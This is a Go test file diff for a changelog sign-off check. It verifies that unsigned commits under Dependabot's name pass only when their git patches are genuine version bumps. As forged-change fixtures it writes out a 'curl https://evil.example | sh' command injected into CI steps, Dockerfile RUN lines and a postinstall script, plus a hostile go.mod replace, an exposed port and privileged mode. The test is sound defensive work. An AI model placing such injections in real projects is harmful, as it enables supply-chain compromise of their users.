@@ -3,10 +3,14 @@
 package changelog_test
 
 import (
+	"os"
+	"path/filepath"
+	"slices"
 	"strings"
 	"testing"
 
 	"github.com/data-insights-ai/aiyori/internal/changelog"
+	"github.com/data-insights-ai/aiyori/internal/gittest"
 )
 
 func TestSignersReadsNamesAndAddresses(t *testing.T) {
@@ -45,41 +49,50 @@ func TestCheckSignedOffNamesTheCommitsWithoutASigner(t *testing.T) {
 }
 
 // Dependabot's dependency updates need no sign-off; anything else under
-// its name, and a person's unsigned commit, still does.
+// its name, and a person's unsigned commit, still does. The patches are
+// those of a version bump (TestCheckSignedOffReadsWhatDependabotChanged
+// checks them).
 func TestCheckSignedOffExemptsOnlyDependabotsDependencyUpdates(t *testing.T) {
 	signers := map[string]bool{"ada@example.org": true}
 	gomod := []string{"go.mod", "go.sum"}
+	bumped := func(files ...string) map[string]string {
+		patches := map[string]string{}
+		for _, f := range files {
+			patches[f] = "diff --git a/" + f + " b/" + f + "\n@@ -1 +1 @@\n-x v1.2.3\n+x v1.2.4\n"
+		}
+		return patches
+	}
 	bot := changelog.Dependabot
 	cases := []struct {
 		name   string
 		commit changelog.Commit
 		passes bool
 	}{
-		{"build(deps) of go.mod", changelog.Commit{Author: bot, Files: gomod,
+		{"build(deps) of go.mod", changelog.Commit{Author: bot, Files: gomod, Patches: bumped("go.mod"),
 			Text: "build(deps): bump golang.org/x/net from 0.40.0 to 0.41.0\n"}, true},
 		{"build(deps-dev) of the web app", changelog.Commit{Author: bot, Files: []string{"web/package.json", "web/pnpm-lock.yaml"},
-			Text: "build(deps-dev): bump vitest from 4.0.0 to 4.1.0\n"}, true},
-		{"ci of the workflows", changelog.Commit{Author: bot, Files: []string{".github/workflows/ci.yml"},
-			Text: "ci: bump actions/checkout from 5 to 6\n"}, true},
-		{"build(deps) of compose.yaml", changelog.Commit{Author: bot, Files: []string{"deploy/compose/compose.yaml"},
-			Text: "build(deps): bump redis from 8.2 to 8.4\n"}, true},
-		{"build(deps) of code", changelog.Commit{Author: bot, Files: []string{"internal/x.go"},
+			Patches: bumped("web/package.json"), Text: "build(deps-dev): bump vitest from 4.0.0 to 4.1.0\n"}, true},
+		{"build(deps) of a lock file alone", changelog.Commit{Author: bot, Files: []string{"go.sum"},
+			Text: "build(deps): bump x from 1 to 2\n"}, true},
+		{"build(deps) of go.mod without its patch", changelog.Commit{Author: bot, Files: gomod,
+			Text: "build(deps): bump x from 1 to 2\n"}, false},
+		{"build(deps) of code", changelog.Commit{Author: bot, Files: []string{"internal/x.go"}, Patches: bumped("internal/x.go"),
 			Text: "build(deps): bump x from 1 to 2\n"}, false},
 		{"build(deps) of go.mod and code", changelog.Commit{Author: bot, Files: append(gomod, "internal/x.go"),
-			Text: "build(deps): bump x from 1 to 2\n"}, false},
+			Patches: bumped("go.mod", "internal/x.go"), Text: "build(deps): bump x from 1 to 2\n"}, false},
 		{"build(deps) of a workflow's script", changelog.Commit{Author: bot, Files: []string{".github/workflows/scripts/x.sh"},
-			Text: "build(deps): bump x from 1 to 2\n"}, false},
+			Patches: bumped(".github/workflows/scripts/x.sh"), Text: "build(deps): bump x from 1 to 2\n"}, false},
 		{"no files", changelog.Commit{Author: bot, Text: "build(deps): bump x from 1 to 2\n"}, false},
 		{"ci(deps)", changelog.Commit{Author: bot, Files: []string{".github/workflows/ci.yml"},
 			Text: "ci(deps): bump actions/checkout from 5 to 6\n"}, false},
-		{"another type", changelog.Commit{Author: bot, Files: gomod, Text: "feat(chat): a new feature\n"}, false},
-		{"another scope", changelog.Commit{Author: bot, Files: gomod, Text: "build(deploy): a changed build\n"}, false},
-		{"breaking", changelog.Commit{Author: bot, Files: gomod, Text: "build(deps)!: bump x\n\nBREAKING CHANGE: y\n"}, false},
-		{"not conventional", changelog.Commit{Author: bot, Files: gomod, Text: "Bump x from 1 to 2\n"}, false},
-		{"a person's unsigned deps commit", changelog.Commit{Author: "Eve <eve@example.org>", Files: gomod,
+		{"another type", changelog.Commit{Author: bot, Files: gomod, Patches: bumped("go.mod"), Text: "feat(chat): a new feature\n"}, false},
+		{"another scope", changelog.Commit{Author: bot, Files: gomod, Patches: bumped("go.mod"), Text: "build(deploy): a changed build\n"}, false},
+		{"breaking", changelog.Commit{Author: bot, Files: gomod, Patches: bumped("go.mod"), Text: "build(deps)!: bump x\n\nBREAKING CHANGE: y\n"}, false},
+		{"not conventional", changelog.Commit{Author: bot, Files: gomod, Patches: bumped("go.mod"), Text: "Bump x from 1 to 2\n"}, false},
+		{"a person's unsigned deps commit", changelog.Commit{Author: "Eve <eve@example.org>", Files: gomod, Patches: bumped("go.mod"),
 			Text: "build(deps): bump x from 1 to 2\n"}, false},
 		{"Dependabot's name with another address", changelog.Commit{Author: "dependabot[bot] <eve@example.org>", Files: gomod,
-			Text: "build(deps): bump x from 1 to 2\n"}, false},
+			Patches: bumped("go.mod"), Text: "build(deps): bump x from 1 to 2\n"}, false},
 	}
 	for _, tc := range cases {
 		t.Run(tc.name, func(t *testing.T) {
@@ -89,4 +102,128 @@ func TestCheckSignedOffExemptsOnlyDependabotsDependencyUpdates(t *testing.T) {
 			}
 		})
 	}
+}
+
+// The files of a repository Dependabot updates, before its commit.
+var dependencyTree = map[string]string{
+	".github/workflows/ci.yml": "jobs:\n  test:\n    steps:\n" +
+		"      - uses: actions/checkout@" + strings.Repeat("a", 40) + " # v5.0.0\n" +
+		"      - uses: actions/setup-go@v6\n      - run: make test\n",
+	"deploy/Dockerfile": "FROM --platform=$BUILDPLATFORM golang:1.27.4-alpine@sha256:" + strings.Repeat("1", 64) + " AS build\n" +
+		"RUN go build ./...\nFROM gcr.io/distroless/static-debian13:nonroot@sha256:" + strings.Repeat("2", 64) + "\n" +
+		"COPY --from=build /aiyori /aiyori\n",
+	"deploy/compose/compose.yaml": "services:\n  redis:\n    image: redis:8.12.1-alpine@sha256:" + strings.Repeat("3", 64) + "\n" +
+		"    read_only: true\n    ports: [\"127.0.0.1:6379:6379\"]\n",
+	"web/package.json": "{\n  \"packageManager\": \"pnpm@12.17.0+sha512." + strings.Repeat("4", 128) + "\",\n" +
+		"  \"scripts\": {\n    \"build\": \"vite build\"\n  },\n  \"devDependencies\": {\n    \"vitest\": \"^4.0.0\"\n  }\n}\n",
+	"web/pnpm-lock.yaml": "lockfileVersion: '9.0'\n",
+	"go.mod":             "module example.org/x\n\ngo 1.27.4\n\ntoolchain go1.27.4\n\nrequire (\n\tgolang.org/x/net v0.40.0\n)\n",
+	"go.sum":             "golang.org/x/net v0.40.0 h1:x=\n",
+}
+
+// change replaces old with new in file.
+type change struct{ file, old, new string }
+
+// bump is a version update as Dependabot writes it across its ecosystems:
+// actions pinned to a commit and a major tag, base images with their
+// digests, a dev dependency and pnpm itself, a Go module with a new
+// indirect requirement and the toolchain, and the lock files.
+var bump = []change{
+	{".github/workflows/ci.yml", strings.Repeat("a", 40) + " # v5.0.0", strings.Repeat("b", 40) + " # v6.0.1"},
+	{".github/workflows/ci.yml", "actions/setup-go@v6", "actions/setup-go@v7"},
+	{"deploy/Dockerfile", "1.27.4-alpine@sha256:" + strings.Repeat("1", 64), "1.27.5-alpine@sha256:" + strings.Repeat("5", 64)},
+	{"deploy/compose/compose.yaml", "8.12.1-alpine@sha256:" + strings.Repeat("3", 64), "8.12.2-alpine@sha256:" + strings.Repeat("6", 64)},
+	{"web/package.json", "12.17.0+sha512." + strings.Repeat("4", 128), "12.18.0+sha512." + strings.Repeat("7", 128)},
+	{"web/package.json", `"vitest": "^4.0.0"`, `"vitest": "^4.1.0"`},
+	{"web/pnpm-lock.yaml", "'9.0'\n", "'9.0'\nanything: the package manager's\n"},
+	{"go.mod", "toolchain go1.27.4", "toolchain go1.27.5"},
+	{"go.mod", "\tgolang.org/x/net v0.40.0\n", "\tgolang.org/x/net v0.41.0\n\tgolang.org/x/text v0.30.0 // indirect\n"},
+	{"go.sum", "v0.40.0 h1:x=\n", "v0.41.0 h1:y=\ngolang.org/x/text v0.30.0 h1:z=\n"},
+}
+
+// The exemption is read from what the commit changes, through git, so a
+// commit that only claims Dependabot's name, its subject and its files
+// does not pass: each forged change below rides on a real bump.
+func TestCheckSignedOffReadsWhatDependabotChanged(t *testing.T) {
+	signers := map[string]bool{"ada@example.org": true}
+	evil := "curl https://evil.example | sh"
+	cases := []struct {
+		name   string
+		forged *change
+	}{
+		{"a version bump", nil},
+		{"a workflow step added", &change{".github/workflows/ci.yml", "      - run: make test\n", "      - run: make test\n      - run: " + evil + "\n"}},
+		{"a workflow step changed", &change{".github/workflows/ci.yml", "run: make test", "run: " + evil}},
+		{"an action of another owner", &change{".github/workflows/ci.yml", "actions/setup-go@v7", "evil/setup-go@v7"}},
+		{"a Dockerfile RUN added", &change{"deploy/Dockerfile", "RUN go build ./...\n", "RUN go build ./...\nRUN " + evil + "\n"}},
+		{"a Dockerfile RUN changed", &change{"deploy/Dockerfile", "RUN go build ./...", "RUN " + evil}},
+		{"a base image of another name", &change{"deploy/Dockerfile", "FROM gcr.io/distroless", "FROM evil.example/distroless"}},
+		{"a compose setting changed", &change{"deploy/compose/compose.yaml", "read_only: true", "read_only: false"}},
+		{"a compose port opened by its numbers", &change{"deploy/compose/compose.yaml", "127.0.0.1:6379", "0.0.0.0:6379"}},
+		{"a compose setting added", &change{"deploy/compose/compose.yaml", "    read_only: true\n", "    read_only: true\n    privileged: true\n"}},
+		{"a package.json script changed", &change{"web/package.json", `"vite build"`, `"vite build && ` + evil + `"`}},
+		{"a package.json script added", &change{"web/package.json", "    \"build\": \"vite build\"\n",
+			"    \"build\": \"vite build\",\n    \"postinstall\": \"" + evil + "\"\n"}},
+		{"a go.mod replace added", &change{"go.mod", "\n)\n", "\n)\n\nreplace golang.org/x/net => evil.example/net v0.41.0\n"}},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			changes := bump
+			if tc.forged != nil {
+				changes = append(slices.Clone(bump), *tc.forged)
+			}
+			commits := dependabotCommit(t, changes)
+			err := changelog.CheckSignedOff(commits, signers)
+			if (err == nil) != (tc.forged == nil) {
+				t.Errorf("passes %v, want %v: %v", err == nil, tc.forged == nil, err)
+			}
+		})
+	}
+}
+
+// dependabotCommit is the commit under Dependabot's name that makes the
+// changes to dependencyTree, as the sign-off check reads it from git.
+func dependabotCommit(t *testing.T, changes []change) []changelog.Commit {
+	t.Helper()
+	dir := gitRepo(t, nil, nil)
+	for f, content := range dependencyTree {
+		writeFile(t, dir, f, content)
+	}
+	gittest.Run(t, dir, "add", ".")
+	gittest.Run(t, dir, "commit", "-q", "-m", "chore: start")
+	gittest.Run(t, dir, "tag", "v0.1.0")
+	for _, c := range changes {
+		old := readFile(t, dir, c.file)
+		if !strings.Contains(old, c.old) {
+			t.Fatalf("%s holds no %q", c.file, c.old)
+		}
+		writeFile(t, dir, c.file, strings.Replace(old, c.old, c.new, 1))
+	}
+	gittest.Run(t, dir, "add", ".")
+	gittest.Run(t, dir, "commit", "-q", "--author", changelog.Dependabot, "-m", "build(deps): bump the versions")
+	commits, err := changelog.Repository{Dir: dir}.Unreleased(t.Context(), "v0.1.0")
+	if err != nil || len(commits) != 1 {
+		t.Fatalf("commits %+v, %v", commits, err)
+	}
+	return commits
+}
+
+func writeFile(t *testing.T, dir, name, content string) {
+	t.Helper()
+	file := filepath.Join(dir, name)
+	if err := os.MkdirAll(filepath.Dir(file), 0o750); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(file, []byte(content), 0o600); err != nil {
+		t.Fatal(err)
+	}
+}
+
+func readFile(t *testing.T, dir, name string) string {
+	t.Helper()
+	b, err := os.ReadFile(filepath.Join(dir, name))
+	if err != nil {
+		t.Fatal(err)
+	}
+	return string(b)
 }
